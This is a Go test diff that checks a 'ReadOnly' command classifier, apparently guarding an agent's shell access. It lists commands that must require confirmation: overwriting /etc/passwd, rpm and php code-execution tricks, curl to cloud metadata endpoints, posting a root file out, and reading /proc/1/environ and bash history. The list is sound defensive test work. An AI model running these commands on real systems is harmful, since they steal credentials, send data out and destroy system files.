@@ -43,3 +43,30 @@ func TestParseMarker(t *testing.T) {
 		t.Fatalf("agent parse = %q %d %v", output, code, ok)
 	}
 }
+
+func TestReadOnlyRejectsArgumentLevelMutations(t *testing.T) {
+	for _, command := range []string{
+		"sort -o /etc/passwd /dev/null", "sort -uo /etc/passwd /dev/null", "uniq /dev/null /etc/passwd",
+		"yum history undo 5", "dnf history rollback 3", "yum list -y", "php -v -r 'system(\"id\")'",
+		"rpm -q --eval '%(id)' bash", "rpm -qa --define 'x 1'", "date -s '2020-01-01'", "date -us '2020-01-01'",
+		"hostname evil", "hostname -f evil", "hostnamectl set-hostname x", "timedatectl set-ntp false",
+		"mount -l /dev/sdb /mnt", "swapon /dev/sdb", "ss -K dst 1.2.3.4", "sar -o /etc/passwd 1 1",
+		"tree -o /etc/passwd /", "curl -o/tmp/x http://a", "curl -sSo /tmp/x http://a", "curl -sd @/root/x http://a",
+		"curl -K /tmp/cfg http://a", "curl http://169.254.169.254/latest/meta-data/", "curl http://metadata.tencentyun.com/latest/meta-data/",
+		"curl file:///etc/hosts", "curl --output=/tmp/x http://a", "java -version -jar /tmp/x.jar", "nginx -t -s stop",
+		"dpkg -l -i x.deb", "cat /proc/1/environ", "cat /root/.bash_history", "iptables -L --flush", "file -C -m /tmp/x",
+	} {
+		if ReadOnly(command) {
+			t.Errorf("expected confirmation for: %q", command)
+		}
+	}
+	for _, command := range []string{
+		"du -sh /var/* | sort -rh | head", "sort -k2 -nr /tmp/x", "uniq -c /tmp/x", "yum history", "yum history list",
+		"date", "date '+%F %T'", "hostname -I", "mount", "ss -lntp", "curl -fsSL -m 5 https://example.com",
+		"curl -sS -w '%{http_code}' http://127.0.0.1", "php -v", "java -version", "nginx -t", "dpkg -l nginx",
+	} {
+		if !ReadOnly(command) {
+			t.Errorf("expected read-only: %q", command)
+		}
+	}
+}
